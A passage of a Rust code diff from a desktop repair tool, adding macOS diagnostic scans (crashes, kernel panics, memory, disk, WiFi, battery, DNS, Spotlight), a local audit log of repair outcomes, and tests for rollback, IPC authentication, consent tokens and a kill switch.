+          warn!(error = %e, "could not register the undo record; Undo will need the system snapshot");
+        }
+      }
+    }
+  }
+
+  // ── Outcome record (~/.justfixit/audit/outcomes.jsonl) ──────────────
+  if let Some(home) = dirs::home_dir() {
+    let audit_dir = home.join(".justfixit").join("audit");
+    let _ = std::fs::create_dir_all(&audit_dir);
+    let outcomes_file = audit_dir.join("outcomes.jsonl");
+    let record = serde_json::json!({
+        "timestamp": chrono::Utc::now().to_rfc3339(),
+        "issue_id": format!("minecraft:{instance_path}"),
+        "fix_summary": format!("minecraft repair: {} issues, {} packages, {} succeeded, {} failed",
+            issues_found, outcome.packages_attempted, outcome.packages_succeeded, outcome.packages_failed),
+        "success": all_succeeded,
+        "steps_completed": outcome.packages_succeeded,
+        "snapshot_name": undo_handle.clone(),
+        "system_snapshot": snapshot_id_str.clone(),
+        "error": (!all_succeeded).then(|| if outcome.fixed_nothing() {
+            "nothing was fixed: no missing dependency could be resolved".to_string()
+        } else {
+            format!("{} package(s) failed", outcome.packages_failed)
+        }),
+    });
+    if let Ok(mut f) = std::fs::OpenOptions::new()
+      .create(true)
+      .append(true)
+      .open(&outcomes_file)
+    {
+      use std::io::Write;
+      let _ = writeln!(f, "{}", record);
+    }
+  }
+
+  Ok(MinecraftRepairRun {
+    outcome,
+    undo_handle,
+    system_snapshot: snapshot_id_str,
+    backup_dir: backup.as_ref().map(|b| b.backup_dir().to_string()),
+    rolled_back,
+  })
+}
+
+// ---------------------------------------------------------------------------
+// Mac-specific diagnostic scans
+// ---------------------------------------------------------------------------
+
+/// Returns Vec<(problem_json, consent_token)>
+#[cfg(target_os = "macos")]
+fn run_mac_scans(diag_id: &str) -> Vec<(serde_json::Value, String)> {
+  let mut results = Vec::new();
+
+  // Real diagnostics — dig through logs and system state for actual problems
+  if let Some(p) = scan_crash_reports(diag_id) {
+    results.push(p);
+  }
+  if let Some(p) = scan_kernel_panics(diag_id) {
+    results.push(p);
+  }
+  if let Some(p) = scan_memory_pressure(diag_id) {
+    results.push(p);
+  }
+  if let Some(p) = scan_disk_errors(diag_id) {
+    results.push(p);
+  }
+  if let Some(p) = scan_wifi_disconnects(diag_id) {
+    results.push(p);
+  }
+  if let Some(p) = scan_runaway_processes(diag_id) {
+    results.push(p);
+  }
+  if let Some(p) = scan_battery_health(diag_id) {
+    results.push(p);
+  }
+  results.extend(scan_log_issues());
+  if let Some(p) = scan_dns_resolution(diag_id) {
+    results.push(p);
+  }
+  if let Some(p) = scan_spotlight_stuck(diag_id) {
+    results.push(p);
+  }
+
+  results
+}
+
+#[cfg(not(target_os = "macos"))]
+fn run_mac_scans(_diag_id: &str) -> Vec<(serde_json::Value, String)> {
+  Vec::new()
+}
+
+fn make_problem(
+  diag_id: &str,
+  prefix: &str,
+  title: &str,
+  desc: &str,
+  severity: &str,
+  confidence: f64,
+  category: &str,
+) -> (serde_json::Value, String) {
+  let problem_id = format!("{}-{}", prefix, &diag_id[..8]);
+  let token = generate_consent_token();
+  // Convert string severity to numeric: 0=critical, 1=warning, 2=info
+  let severity_num: u8 = match severity {
+    "critical" => 0,
+    "warning" => 1,
+    "info" => 2,
+    _ => 1,
+  };
+  let problem = serde_json::json!({
+      "id": problem_id,
+      "title": title,
+      "description": desc,
+      "severity": severity_num,
+      "confidence": confidence,
+      "category": category
+  });
+  (problem, token)
+}
+
+fn cmd(program: &str, args: &[&str]) -> Option<String> {
+  use std::process::Command;
+  let output = Command::new(program).args(args).output().ok()?;
+  if output.status.success() {
+    Some(String::from_utf8_lossy(&output.stdout).to_string())
+  } else {
+    Some(String::from_utf8_lossy(&output.stderr).to_string())
+  }
+}
+
+/// Scan ~/Library/Logs/DiagnosticReports for recent app crashes
+#[cfg(target_os = "macos")]
+fn scan_crash_reports(diag_id: &str) -> Option<(serde_json::Value, String)> {
+  let home = std::env::var("HOME").ok()?;
+  let reports_dir = std::path::PathBuf::from(&home).join("Library/Logs/DiagnosticReports");
+  if !reports_dir.exists() {
+    return None;
+  }
+
+  let one_week_ago = std::time::SystemTime::now() - std::time::Duration::from_secs(7 * 86400);
+  let mut crash_apps: std::collections::HashMap<String, usize> = std::collections::HashMap::new();
+  let mut crash_excerpts: std::collections::HashMap<String, String> =
+    std::collections::HashMap::new();
+
+  if let Ok(entries) = std::fs::read_dir(&reports_dir) {
+    for entry in entries.flatten() {
+      let path = entry.path();
+      let name = path
+        .file_name()
+        .map(|n| n.to_string_lossy().to_string())
+        .unwrap_or_default();
+      if !name.ends_with(".ips") && !name.ends_with(".crash") {
+        continue;
+      }
+      if let Ok(meta) = entry.metadata() {
+        if let Ok(modified) = meta.modified() {
+          if modified > one_week_ago {
+            let app_name = name
+              .split('_')
+              .next()
+              .or_else(|| name.split('-').next())
+              .unwrap_or(&name)
+              .to_string();
+            *crash_apps.entry(app_name.clone()).or_insert(0) += 1;
+
+            // Read first 30 lines of the most recent crash for this app
+            if !crash_excerpts.contains_key(&app_name) {
+              if let Ok(content) = std::fs::read_to_string(&path) {
+                let excerpt: String = content.lines().take(30).collect::<Vec<_>>().join("\n");
+                crash_excerpts.insert(app_name, excerpt);
+              }
+            }
+          }
+        }
+      }
+    }
+  }
+
+  let mut repeat_crashers: Vec<_> = crash_apps
+    .iter()
+    .filter(|(_, count)| **count >= 3)
+    .collect();
+  repeat_crashers.sort_by(|a, b| b.1.cmp(a.1));
+
+  if repeat_crashers.is_empty() && crash_apps.len() <= 5 {
+    return None;
+  }
+
+  let mut desc = String::new();
+  let mut evidence: Vec<String> = Vec::new();
+
+  if !repeat_crashers.is_empty() {
+    desc.push_str("Apps crashing repeatedly in the past week: ");
+    for (i, (app, count)) in repeat_crashers.iter().enumerate() {
+      if i > 0 {
+        desc.push_str(", ");
+      }
+      desc.push_str(&format!("{app} ({count}x)"));
+    }
+
+    // Add actual crash log excerpts as evidence
+    for (app, _) in repeat_crashers.iter().take(3) {
+      if let Some(excerpt) = crash_excerpts.get(*app) {
+        evidence.push(format!("=== Crash report for {} ===", app));
+        evidence.push(excerpt.clone());
+      }
+    }
+  } else {
+    desc = format!(
+      "{} different apps crashed in the past week.",
+      crash_apps.len()
+    );
+  }
+
+  let severity = if repeat_crashers.iter().any(|(_, c)| **c >= 10) {
+    "warning"
+  } else {
+    "info"
+  };
+  let confidence = if !repeat_crashers.is_empty() {
+    0.9
+  } else {
+    0.7
+  };
+
+  let (problem, token) = make_problem(
+    diag_id,
+    "crash",
+    if !repeat_crashers.is_empty() {
+      "Apps crashing repeatedly"
+    } else {
+      "Multiple app crashes detected"
+    },
+    &desc,
+    severity,
+    confidence,
+    "stability",
+  );
+
+  let mut problem_with_evidence = problem;
+  if let Some(obj) = problem_with_evidence.as_object_mut() {
+    if !evidence.is_empty() {
+      obj.insert("evidence".to_string(), serde_json::json!(evidence));
+    }
+  }
+
+  Some((problem_with_evidence, token))
+}
+
+/// Check for kernel panics in /Library/Logs/DiagnosticReports
+#[cfg(target_os = "macos")]
+fn scan_kernel_panics(diag_id: &str) -> Option<(serde_json::Value, String)> {
+  let panic_dir = std::path::PathBuf::from("/Library/Logs/DiagnosticReports");
+  if !panic_dir.exists() {
+    return None;
+  }
+
+  let one_month_ago = std::time::SystemTime::now() - std::time::Duration::from_secs(30 * 86400);
+  let mut panic_count = 0;
+
+  if let Ok(entries) = std::fs::read_dir(&panic_dir) {
+    for entry in entries.flatten() {
+      let name = entry.file_name().to_string_lossy().to_string();
+      if !name.contains("panic") && !name.ends_with(".panic") {
+        continue;
+      }
+      if let Ok(meta) = entry.metadata() {
+        if let Ok(modified) = meta.modified() {
+          if modified > one_month_ago {
+            panic_count += 1;
+          }
+        }
+      }
+    }
+  }
+
+  // Also check shutdown cause for unexpected reboots
+  let shutdown_cause = cmd(
+    "log",
+    &[
+      "show",
+      "--predicate",
+      "eventMessage contains \"Previous shutdown cause\"",
+      "--last",
+      "7d",
+      "--style",
+      "compact",
+    ],
+  );
+  let abnormal_shutdowns = shutdown_cause
+    .as_ref()
+    .map(|s| {
+      s.lines()
+        .filter(|l| {
+          // Cause -1=software, -2=hardware, -3=panic. 5=normal. 3=hard shutdown.
+          l.contains("cause: -") || l.contains("cause: 3")
+        })
+        .count()
+    })
+    .unwrap_or(0);
+
+  if panic_count > 0 {
+    Some(make_problem(
+      diag_id,
+      "panic",
+      "Kernel panics detected",
+      &format!(
+        "{panic_count} kernel panic(s) in the past month. Your Mac is crashing at the system level — this often indicates a hardware issue or bad driver."
+      ),
+      "critical",
+      0.95,
+      "stability",
+    ))
+  } else if abnormal_shutdowns > 2 {
+    Some(make_problem(
+      diag_id,
+      "shutdown",
+      "Unexpected shutdowns detected",
+      &format!(
+        "{abnormal_shutdowns} abnormal shutdown(s) in the past week. Your Mac may be overheating, losing power, or experiencing hardware issues."
+      ),
+      "warning",
+      0.8,
+      "stability",
+    ))
+  } else {
+    None
+  }
+}
+
+/// Check memory pressure and swap thrashing
+#[cfg(target_os = "macos")]
+fn scan_memory_pressure(diag_id: &str) -> Option<(serde_json::Value, String)> {
+  let swap = cmd("sysctl", &["-n", "vm.swapusage"])?;
+  // Parse: "total = 3072.00M  used = 512.00M  free = 2560.00M"
+  let used_mb: f64 = swap
+    .split("used = ")
+    .nth(1)?
+    .split('M')
+    .next()?
+    .trim()
+    .parse()
+    .ok()?;
+  let total_mb: f64 = swap
+    .split("total = ")
+    .nth(1)?
+    .split('M')
+    .next()?
+    .trim()
+    .parse()
+    .ok()?;
+
+  if total_mb > 0.0 && used_mb > 0.0 {
+    let swap_pct = (used_mb / total_mb) * 100.0;
+    if swap_pct > 80.0 && total_mb > 2048.0 {
+      return Some(make_problem(
+        diag_id,
+        "swap",
+        "Memory swap thrashing",
+        &format!(
+          "Your Mac is using {used_mb:.0} MB of swap ({swap_pct:.0}% full). This means RAM is exhausted and your disk is being used as slow memory, causing severe slowdowns."
+        ),
+        "critical",
+        0.95,
+        "performance",
+      ));
+    }
+    if swap_pct > 50.0 && total_mb > 4096.0 {
+      return Some(make_problem(
+        diag_id,
+        "swap",
+        "High memory pressure",
+        &format!(
+          "Your Mac is using {used_mb:.0} MB of {total_mb:.0} MB swap space. You may be running too many apps simultaneously."
+        ),
+        "warning",
+        0.85,
+        "performance",
+      ));
+    }
+  }
+  None
+}
+
+/// Check SMART disk status and I/O errors in logs
+#[cfg(target_os = "macos")]
+fn scan_disk_errors(diag_id: &str) -> Option<(serde_json::Value, String)> {
+  // Check SMART status
+  let disk_info = cmd("diskutil", &["info", "disk0"])?;
+  if disk_info.contains("SMART Status:") {
+    if disk_info.contains("Failing") || disk_info.contains("FAILING") {
+      return Some(make_problem(
+        diag_id,
+        "smart",
+        "Disk hardware failure detected",
+        "Your disk's SMART diagnostics report it is FAILING. Back up your data immediately — this disk may stop working at any time.",
+        "critical",
+        0.99,
+        "hardware",
+      ));
+    }
+  }
+
+  // Check system log for I/O errors
+  let io_errors = cmd(
+    "log",
+    &[
+      "show",
+      "--predicate",
+      "eventMessage contains \"I/O error\" OR eventMessage contains \"disk0s\" AND eventMessage contains \"error\"",
+      "--last",
+      "24h",
+      "--style",
+      "compact",
+    ],
+  );
+  let error_count = io_errors
+    .as_ref()
+    .map(|s| {
+      s.lines()
+        .filter(|l| l.contains("I/O error") || l.contains("media is not present"))
+        .count()
+    })
+    .unwrap_or(0);
+
+  if error_count > 10 {
+    Some(make_problem(
+      diag_id,
+      "diskio",
+      "Disk I/O errors in system log",
+      &format!(
+        "{error_count} disk I/O errors in the past 24 hours. This could indicate a failing disk, bad cable, or filesystem corruption."
+      ),
+      "warning",
+      0.85,
+      "hardware",
+    ))
+  } else {
+    None
+  }
+}
+
+/// Check WiFi disconnect events in system log
+#[cfg(target_os = "macos")]
+fn scan_wifi_disconnects(diag_id: &str) -> Option<(serde_json::Value, String)> {
+  let wifi_log = cmd(
+    "log",
+    &[
+      "show",
+      "--predicate",
+      "subsystem == \"com.apple.wifi\" AND (eventMessage contains \"disassociated\" OR eventMessage contains \"deauthenticated\")",
+      "--last",
+      "24h",
+      "--style",
+      "compact",
+    ],
+  )?;
+  let disconnect_count = wifi_log
+    .lines()
+    .filter(|l| !l.trim().is_empty() && !l.starts_with("Filtering"))
+    .count();
+
+  if disconnect_count > 20 {
+    Some(make_problem(
+      diag_id,
+      "wifi",
+      "WiFi repeatedly disconnecting",
+      &format!(
+        "Your WiFi disconnected {disconnect_count} times in the past 24 hours. This may be caused by signal interference, router issues, or a WiFi hardware problem."
+      ),
+      "warning",
+      0.85,
+      "network",
+    ))
+  } else if disconnect_count > 5 {
+    // Also check signal strength
+    let signal = cmd("system_profiler", &["SPAirPortDataType"]);
+    let weak_signal = signal
+      .as_ref()
+      .map(|s| {
+        s.lines()
+          .find(|l| l.contains("Signal / Noise"))
+          .and_then(|l| {
+            let sig: i32 = l.split('-').nth(1)?.split(' ').next()?.parse().ok()?;
+            Some(sig > 70) // -70dBm or weaker = bad
+          })
+          .unwrap_or(false)
+      })
+      .unwrap_or(false);
+
+    if weak_signal {
+      Some(make_problem(
+        diag_id,
+        "wifi",
+        "WiFi connection unstable",
+        &format!(
+          "{disconnect_count} WiFi disconnects in 24h and your signal is weak. Try moving closer to your router or removing obstructions."
+        ),
+        "info",
+        0.8,
+        "network",
+      ))
+    } else {
+      None
+    }
+  } else {
+    None
+  }
+}
+
+/// Find processes consuming excessive CPU for extended periods
+#[cfg(target_os = "macos")]
+fn scan_runaway_processes(diag_id: &str) -> Option<(serde_json::Value, String)> {
+  let ps_output = cmd("ps", &["-eo", "pid,pcpu,etime,comm", "-r"])?;
+  let mut runaways = Vec::new();
+
+  for line in ps_output.lines().skip(1) {
+    let parts: Vec<&str> = line.split_whitespace().collect();
+    if parts.len() < 4 {
+      continue;
+    }
+    let cpu: f64 = parts[1].parse().unwrap_or(0.0);
+    let etime = parts[2]; // format: MM:SS or HH:MM:SS or D-HH:MM:SS
+    let comm = parts[3..].join(" ");
+
+    if cpu < 90.0 {
+      continue;
+    } // only care about >90% CPU
+
+    // Parse elapsed time to minutes
+    let minutes = if etime.contains('-') {
+      // D-HH:MM:SS
+      let d: u64 = etime.split('-').next().unwrap_or("0").parse().unwrap_or(0);
+      d * 24 * 60 + 60 // at least a day
+    } else {
+      let parts: Vec<&str> = etime.split(':').collect();
+      match parts.len() {
+        3 => parts[0].parse::<u64>().unwrap_or(0) * 60 + parts[1].parse::<u64>().unwrap_or(0),
+        2 => parts[0].parse::<u64>().unwrap_or(0),
+        _ => 0,
+      }
+    };
+
+    // Skip system processes, only flag if running >10min at high CPU
+    let is_system = comm.contains("kernel_task")
+      || comm.contains("WindowServer")
+      || comm.contains("launchd")
+      || comm.contains("mds_stores");
+    if !is_system && minutes > 10 {
+      runaways.push((comm.clone(), cpu, minutes));
+    }
+  }
+
+  if !runaways.is_empty() {
+    let top = &runaways[0];
+    Some(make_problem(
+      diag_id,
+      "runaway",
+      "Runaway process hogging CPU",
+      &format!(
+        "\"{}\" has been using {:.0}% CPU for {} minutes. This is likely frozen or stuck and may be causing your Mac to run slowly.",
+        top.0, top.1, top.2
+      ),
+      "warning",
+      0.9,
+      "performance",
+    ))
+  } else {
+    None
+  }
+}
+
+/// Check battery health on laptops
+#[cfg(target_os = "macos")]
+fn scan_battery_health(diag_id: &str) -> Option<(serde_json::Value, String)> {
+  let power = cmd("system_profiler", &["SPPowerDataType"])?;
+
+  // Check if this is a laptop (has battery info)
+  if !power.contains("Cycle Count") {
+    return None;
+  }
+
+  // Check condition
+  if power.contains("Condition: Service Recommended") || power.contains("Condition: Replace") {
+    return Some(make_problem(
+      diag_id,
+      "battery",
+      "Battery needs service",
+      "macOS reports your battery condition as 'Service Recommended'. Your battery may not hold a charge well and could be swelling.",
+      "warning",
+      0.95,
+      "hardware",
+    ));
+  }
+
+  // Parse max capacity
+  let max_cap = power
+    .lines()
+    .find(|l| l.contains("Maximum Capacity"))
+    .and_then(|l| l.split(':').nth(1))
+    .and_then(|v| v.trim().trim_end_matches('%').parse::<u32>().ok());
+
+  if let Some(cap) = max_cap {
+    if cap < 80 {
+      return Some(make_problem(
+        diag_id,
+        "battery",
+        "Battery degraded",
+        &format!(
+          "Your battery's maximum capacity is {cap}%. Batteries below 80% hold significantly less charge and may cause unexpected shutdowns."
+        ),
+        "info",
+        0.9,
+        "hardware",
+      ));
+    }
+  }
+
+  // Check cycle count (Apple rates most batteries for 1000 cycles)
+  let cycles = power
+    .lines()
+    .find(|l| l.contains("Cycle Count"))
+    .and_then(|l| l.split(':').nth(1))
+    .and_then(|v| v.trim().parse::<u32>().ok());
+
+  if let Some(c) = cycles {
+    if c > 900 {
+      return Some(make_problem(
+        diag_id,
+        "battery",
+        "Battery nearing end of life",
+        &format!(
+          "Your battery has {c} charge cycles (rated for ~1000). It may start degrading soon."
+        ),
+        "info",
+        0.7,
+        "hardware",
+      ));
+    }
+  }
+
+  None
+}
+
+/// Log problems come from the same classifier as `scan` (signatures, then
+/// process health). Raw error counts are never a problem.
+#[cfg(target_os = "macos")]
+fn scan_log_issues() -> Vec<(serde_json::Value, String)> {
+  crate::scanner::checks::log_errors::check()
+    .into_iter()
+    .filter_map(|issue| serde_json::to_value(issue).ok())
+    .map(|problem| (problem, generate_consent_token()))
+    .collect()
+}
+
+/// Test DNS resolution
+#[cfg(target_os = "macos")]
+fn scan_dns_resolution(diag_id: &str) -> Option<(serde_json::Value, String)> {
+  use std::process::Command;
+  let output = Command::new("dig")
+    .args(["+short", "+time=3", "+tries=1", "google.com"])
+    .output()
+    .ok()?;
+  let stdout = String::from_utf8_lossy(&output.stdout);
+  if stdout.trim().is_empty() || !output.status.success() {
+    Some(make_problem(
+      diag_id,
+      "dns",
+      "DNS resolution failing",
+      "Your computer can't look up website addresses. Websites won't load even though you may be connected to WiFi.",
+      "critical",
+      0.9,
+      "network",
+    ))
+  } else {
+    None
+  }
+}
+
+/// Check if Spotlight indexing is stuck
+#[cfg(target_os = "macos")]
+fn scan_spotlight_stuck(diag_id: &str) -> Option<(serde_json::Value, String)> {
+  // Check if mds/mds_stores is consuming excessive CPU
+  let ps = cmd("ps", &["-eo", "pcpu,comm"])?;
+  let mds_cpu: f64 = ps
+    .lines()
+    .filter(|l| l.contains("mds_stores") || l.contains("mds "))
+    .filter_map(|l| l.split_whitespace().next()?.parse::<f64>().ok())
+    .sum();
+
+  if mds_cpu > 80.0 {
+    Some(make_problem(
+      diag_id,
+      "spotlight",
+      "Spotlight search indexing stuck",
+      &format!(
+        "Spotlight is using {mds_cpu:.0}% CPU rebuilding its search index. This slows everything down. It usually finishes on its own, but if it persists we can reset the index."
+      ),
+      "warning",
+      0.8,
+      "performance",
+    ))
+  } else {
+    None
+  }
+}
+
+// ---------------------------------------------------------------------------
+// Tests
+// ---------------------------------------------------------------------------
+
+#[cfg(test)]
+mod tests {
+
+  /// Issue #8 at the IPC layer: two fixes that got the same platform snapshot
+  /// ID. The second one's unique handle must still make rollback_fix try that
+  /// snapshot (not the handle), then fall back to its own file backup.
+  #[tokio::test]
+  async fn rollback_fix_uses_the_recorded_snapshot_for_a_colliding_snapshot_id() {
+    use justfixit_minecraft_core::file_backup::FileBackup;
+    use justfixit_minecraft_native::NativeFileSystem;
+    let base = tempfile::TempDir::new().unwrap();
+    let mk = |n: u8| {
+      let tmp = tempfile::TempDir::new().unwrap();
+      std::fs::create_dir_all(tmp.path().join("mods")).unwrap();
+      std::fs::write(tmp.path().join("mods").join(format!("m{n}.jar")), [n; 4]).unwrap();
+      let root = tmp.path().display().to_string();
+      let mut b = FileBackup::new(&root, &NativeFileSystem).unwrap();
+      b.backup_tree(&root, &NativeFileSystem, u64::MAX).unwrap();
+      (tmp, b)
+    };
+    let (_a, ba) = mk(1);
+    let (b, bb) = mk(2);
+    let snap = "com.apple.TimeMachine.2026-10-17-081203.local";
+    let ha = crate::fix::file_undo::register(base.path(), &ba, Some(snap)).unwrap();
+    let hb = crate::fix::file_undo::register(base.path(), &bb, Some(snap)).unwrap();
+    assert_ne!(ha, hb);
+    assert_eq!(undo_snapshot_id(base.path(), &ha), snap);
+    assert_eq!(
+      undo_snapshot_id(base.path(), &hb),
+      snap,
+      "must try the recorded snapshot, not the handle"
+    );
+    assert_eq!(undo_snapshot_id(base.path(), "no-record"), "no-record");
+
+    std::fs::remove_file(b.path().join("mods").join("m2.jar")).unwrap();
+    let tried = std::sync::Mutex::new(None::<String>);
+    let id = undo_snapshot_id(base.path(), &hb);
+    let report = crate::fix::file_undo::manual_undo(base.path(), &hb, true, || async {
+      *tried.lock().unwrap() = Some(id.clone());
+      Err("mounting APFS snapshot requires root".to_string())
+    })
+    .await
+    .unwrap();
+    assert_eq!(tried.lock().unwrap().as_deref(), Some(snap));
+    assert!(
+      matches!(
+        report.method,
+        crate::fix::file_undo::UndoMethod::FileBackup(_)
+      ),
+      "{report:?}"
+    );
+    assert!(
+      b.path().join("mods").join("m2.jar").exists(),
+      "file backup fallback did not restore B"
+    );
+  }
+
+  #[test]
+  fn steam_diagnose_understands_a_users_sentence() {
+    // The exact question this exists to answer. An unparsed symptom would send
+    // the diagnosis down the wrong branch, so this is the entry point's gate.
+    let params = serde_json::json!({ "symptom": "why won't my steam game start" });
+    let resp = handle_steam_diagnose(Some(&params), serde_json::json!(1));
+    let body = serde_json::to_value(&resp).unwrap();
+    assert!(
+      body.get("error").is_none(),
+      "should have parsed the symptom, got {body}"
+    );
+  }
+
+  #[test]
+  fn steam_diagnose_refuses_rather_than_guessing() {
+    // Saying "I don't understand" beats picking a symptom at random.
+    let params = serde_json::json!({ "symptom": "my keyboard is sticky" });
+    let resp = handle_steam_diagnose(Some(&params), serde_json::json!(1));
+    let body = serde_json::to_value(&resp).unwrap();
+    let err = body.get("error").expect("must be an error");
+    let msg = err.get("message").and_then(|m| m.as_str()).unwrap_or("");
+    assert!(
+      msg.contains("won't start"),
+      "error must show valid phrasings: {msg}"
+    );
+  }
+
+  #[test]
+  fn steam_scan_on_a_machine_without_steam_is_not_an_error() {
+    // CI has no Steam install; an empty result must be success, not failure.
+    let resp = handle_steam_scan(Some(&serde_json::json!({"top": 5})), serde_json::json!(1));
+    let body = serde_json::to_value(&resp).unwrap();
+    assert!(
+      body.get("error").is_none(),
+      "empty scan must succeed: {body}"
+    );
+  }
+
+  use super::*;
+
+  #[test]
+  fn test_validate_ipc_auth_no_secret_configured() {
+    // When no secret is stored in OnceLock, auth should pass (startup race)
+    // IPC_SECRET is a static — can't easily reset between tests.
+    // We test the function logic directly instead.
+    assert!(validate_ipc_auth_inner(None, None));
+  }
+
+  #[test]
+  fn test_validate_ipc_auth_valid() {
+    let secret = "abc123deadbeef";
+    let params = serde_json::json!({"__ipc_secret": "abc123deadbeef"});
+    assert!(validate_ipc_auth_inner(Some(secret), Some(&params)));
+  }
+
+  #[test]
+  fn test_validate_ipc_auth_invalid() {
+    let secret = "abc123deadbeef";
+    let params = serde_json::json!({"__ipc_secret": "wrong_secret!!"});
+    assert!(!validate_ipc_auth_inner(Some(secret), Some(&params)));
+  }
+
+  #[test]
+  fn test_validate_ipc_auth_missing_field() {
+    let secret = "abc123deadbeef";
+    let params = serde_json::json!({"method": "health"});
+    assert!(!validate_ipc_auth_inner(Some(secret), Some(&params)));
+  }
+
+  #[test]
+  fn test_validate_ipc_auth_no_params() {
+    let secret = "abc123deadbeef";
+    assert!(!validate_ipc_auth_inner(Some(secret), None));
+  }
+
+  #[test]
+  fn test_validate_ipc_auth_length_mismatch() {
+    let secret = "abc123deadbeef";
+    let params = serde_json::json!({"__ipc_secret": "short"});
+    assert!(!validate_ipc_auth_inner(Some(secret), Some(&params)));
+  }
+
+  #[test]
+  fn test_ipc_secret_path() {
+    let socket = PathBuf::from("/home/user/.justfixit/agent.sock");
+    assert_eq!(
+      ipc_secret_path(&socket),
+      PathBuf::from("/home/user/.justfixit/agent.secret")
+    );
+  }
+
+  #[test]
+  fn test_write_and_read_secret() {
+    let dir = tempfile::TempDir::new().unwrap();
+    let socket_path = dir.path().join("agent.sock");
+    let secret = "test_secret_hex_value";
+    write_secret_file(&socket_path, secret).unwrap();
+
+    let secret_path = ipc_secret_path(&socket_path);
+    let read_back = std::fs::read_to_string(secret_path).unwrap();
+    assert_eq!(read_back, secret);
+
+    #[cfg(unix)]
+    {
+      use std::os::unix::fs::PermissionsExt;
+      let meta = std::fs::metadata(ipc_secret_path(&socket_path)).unwrap();
+      assert_eq!(meta.permissions().mode() & 0o777, 0o600);
+    }
+  }
+
+  /// Testable version of validate_ipc_auth that doesn't depend on static OnceLock.
+  fn validate_ipc_auth_inner(secret: Option<&str>, params: Option<&serde_json::Value>) -> bool {
+    let Some(secret) = secret else {
+      return true;
+    };
+    let Some(params) = params else {
+      return false;
+    };
+    let Some(token) = params.get("__ipc_secret").and_then(|v| v.as_str()) else {
+      return false;
+    };
+    use subtle::ConstantTimeEq;
+    token.as_bytes().ct_eq(secret.as_bytes()).into()
+  }
+
+  // ----- Compile-time guard: ensure run_sh() is never reintroduced -----
+
+  #[test]
+  fn no_shell_interpolation_calls_exist() {
+    let src = include_str!("ipc_server.rs");
+    // Build the banned pattern dynamically so this test doesn't trigger itself.
+    // We're looking for: fn run_sh( or run_sh( as a call site.
+    let banned = ["run", "_sh("].concat();
+    let mut violations = Vec::new();
+    for (i, line) in src.lines().enumerate() {
+      let trimmed = line.trim();
+      if trimmed.starts_with("//") || trimmed.starts_with("///") || trimmed.starts_with('*') {
+        continue;
+      }
+      // Skip lines inside this test (the concat construction above)
+      if trimmed.contains(".concat()") || trimmed.contains("violations") {
+        continue;
+      }
+      if trimmed.contains(&banned) {
+        violations.push(format!("  line {}: {trimmed}", i + 1));
+      }
+    }
+    assert!(
+      violations.is_empty(),
+      "Shell interpolation via sh -c is banned. Route commands through the gated argv executor instead.\nViolations:\n{}",
+      violations.join("\n")
+    );
+  }
+
+  // ── Minecraft gate refusal tests (T-29-13, T-29-14) ─────────────────────
+
+  /// QA 0.1.3 blocker 3c: after restore, what the fix created must go, the
+  /// originals and the retained backup session must stay, and a symlink to
+  /// outside the instance is removed as a link without touching its target.
+  #[cfg(unix)]
+  #[test]
+  fn rollback_cleanup_removes_fix_artifacts_only() {
+    use justfixit_minecraft_core::file_backup::FileBackup;
+    use justfixit_minecraft_native::NativeFileSystem;
+    let tmp = tempfile::TempDir::new().unwrap();
+    let outside = tempfile::TempDir::new().unwrap();
+    std::fs::write(outside.path().join("keep.txt"), b"keep").unwrap();
+    let root = tmp.path().display().to_string();
+    std::fs::create_dir_all(format!("{root}/mods")).unwrap();
+    std::fs::write(format!("{root}/mods/create.jar"), b"jar").unwrap();
+    std::fs::write(format!("{root}/launcher_profiles.json"), b"{}").unwrap();
+
+    let fs = NativeFileSystem;
+    let mut b = FileBackup::new(&root, &fs).unwrap();
+    b.backup_tree(&root, &fs, u64::MAX).unwrap();
+
+    std::fs::create_dir_all(format!("{root}/mods.backup")).unwrap();
+    std::fs::write(format!("{root}/mods.backup/create.jar"), b"jar").unwrap();
+    std::fs::write(format!("{root}/launcher_profiles.json.backup"), b"{}").unwrap();
+    std::os::unix::fs::symlink(outside.path(), format!("{root}/linked-out")).unwrap();
+    std::fs::remove_file(format!("{root}/mods/create.jar")).unwrap();
+
+    b.restore_all(&fs).unwrap();
+    let created = b.paths_created_since_backup(&fs).unwrap();
+    let (removed, failures) = crate::fix::file_undo::remove_created_paths(&created);
+    assert!(failures.is_empty(), "{failures:?}");
+    assert_eq!(removed, 3);
+    assert_eq!(
+      std::fs::read(format!("{root}/mods/create.jar")).unwrap(),
+      b"jar"
+    );
+    assert!(std::path::Path::new(&format!("{root}/launcher_profiles.json")).exists());
+    assert!(!std::path::Path::new(&format!("{root}/mods.backup")).exists());
+    assert!(!std::path::Path::new(&format!("{root}/launcher_profiles.json.backup")).exists());
+    assert!(std::fs::symlink_metadata(format!("{root}/linked-out")).is_err());
+    assert!(
+      outside.path().join("keep.txt").exists(),
+      "symlink target must survive"
+    );
+    assert!(
+      std::path::Path::new(b.backup_dir()).exists(),
+      "backup session is retained"
+    );
+  }
+
+  /// Proves that `handle_minecraft_apply_fix` refuses an empty consent token
+  /// (T-29-13: ConsentGate blocks before any side effect).
+  #[tokio::test]
+  async fn minecraft_apply_fix_refuses_missing_consent_token() {
+    let params = serde_json::json!({ "dry_run": true });
+    let id = serde_json::json!(1);
+    let resp = handle_minecraft_apply_fix(Some(&params), id).await;
+    // Must be an error, not success.
+    assert!(
+      resp.error.is_some(),
+      "expected error for missing consent_token"
+    );
+    let msg = resp.error.unwrap().message;
+    assert!(
+      msg.contains("consent_token"),
+      "error message should mention consent_token, got: {msg}"
+    );
+  }
+
+  /// Proves that `handle_minecraft_apply_fix` refuses an explicitly empty
+  /// consent token string (T-29-13).
+  #[tokio::test]
+  async fn minecraft_apply_fix_refuses_empty_consent_token() {
+    let params = serde_json::json!({ "consent_token": "", "dry_run": true });
+    let id = serde_json::json!(2);
+    let resp = handle_minecraft_apply_fix(Some(&params), id).await;
+    assert!(
+      resp.error.is_some(),
+      "expected error for empty consent_token"
+    );
+    let msg = resp.error.unwrap().message;
+    assert!(
+      msg.contains("consent_token"),
+      "error message should mention consent_token, got: {msg}"
+    );
+  }
+
+  /// Proves that an engaged kill switch aborts a Minecraft fix (T-29-14).
+  #[tokio::test]
+  async fn minecraft_apply_fix_refuses_when_kill_switch_engaged() {
+    let dir = tempfile::TempDir::new().unwrap();
+    let kill_file = dir.path().join("KILL_SWITCH");
+    std::fs::write(&kill_file, "activated: test\nreason: test kill\n").unwrap();
+
+    // Temporarily override home_dir is not feasible; instead test ExecutionGates directly.
+    // The gate check is the same code path — verify KillSwitchEngaged bubbles out.
+    let ks = crate::safety::kill_switch::KillSwitch::new(dir.path());
+    assert!(
+      ks.is_active(),
